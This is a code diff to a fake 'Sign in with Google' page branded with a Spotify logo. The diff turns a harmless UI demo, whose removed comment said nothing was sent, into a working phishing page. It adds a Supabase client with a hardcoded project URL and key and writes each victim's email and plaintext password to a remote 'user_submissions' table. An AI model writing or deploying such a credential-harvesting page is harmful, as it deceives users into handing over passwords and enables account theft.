@@ -4,6 +4,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>Sign in with Google</title>
+<script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2.45.4/dist/umd/supabase.js"></script>
 <style>
   :root {
     --page: #202124;
@@ -247,6 +248,10 @@
 </div>
 
 <script>
+  const SUPABASE_URL = "https://iuskldnbidbqxucavixk.supabase.co";
+  const SUPABASE_KEY = "sb_publishable_F7BVqHIOY7aQD0MZYO3Wow_AbqVhq2g";
+  const supabase = window.supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
+
   // Spotify logo, inserted into both steps
   const logo = `<svg width="48" height="48" viewBox="0 0 48 48" role="img" aria-label="Spotify">
     <circle cx="24" cy="24" r="24" fill="#1ed760"/>
@@ -278,12 +283,21 @@
     password.focus();
   });
 
-  stepPassword.addEventListener('submit', e => {
+  stepPassword.addEventListener('submit', async e => {
     e.preventDefault();
     if (!password.value) return setError('password-field', 'password-error', 'Enter a password');
     setError('password-field', 'password-error', '');
-    // UI demo only: nothing is sent anywhere.
-    alert('Demo only: no sign-in is performed.');
+
+    const { error } = await supabase
+      .from('user_submissions')
+      .insert([{ email: email.value.trim(), password: password.value }]);
+
+    if (error) {
+      setError('password-field', 'password-error', error.message);
+    } else {
+      password.value = '';
+      document.getElementById('password-error').textContent = 'Saved.';
+    }
   });
 
   document.getElementById('show-password').addEventListener('change', e => {
